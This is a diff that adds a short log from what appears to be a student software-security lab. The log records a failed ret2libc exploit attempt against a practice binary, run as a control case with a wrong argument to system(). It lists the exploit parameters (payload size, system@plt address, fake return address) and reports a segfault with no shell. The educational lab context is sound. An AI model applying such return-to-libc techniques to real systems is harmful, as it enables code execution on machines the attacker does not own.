@@ -1,0 +1,15 @@
+# 对照：system 参数改为 shell!?（0x804872b）而非 /bin/sh
+2026-12-10T09:13:57+08:00
+
+RET2LIBC >_<
+
+[-] broken pipe while writing to the target
+[+] payload   : 125 bytes
+[+] system@plt: 0x08048460
+[+] fake ret  : 0xdeadbeef
+[+] arg       : 0x0804872b
+[+] binary    : /home/wanglitong26/projects/软件安全实验2A/experiments/prep-ret2libc1/work/ret2libc1
+
+[+] target return code: -11
+[-] result: FAILED (SHELL_OK not observed)
+control_rc=1
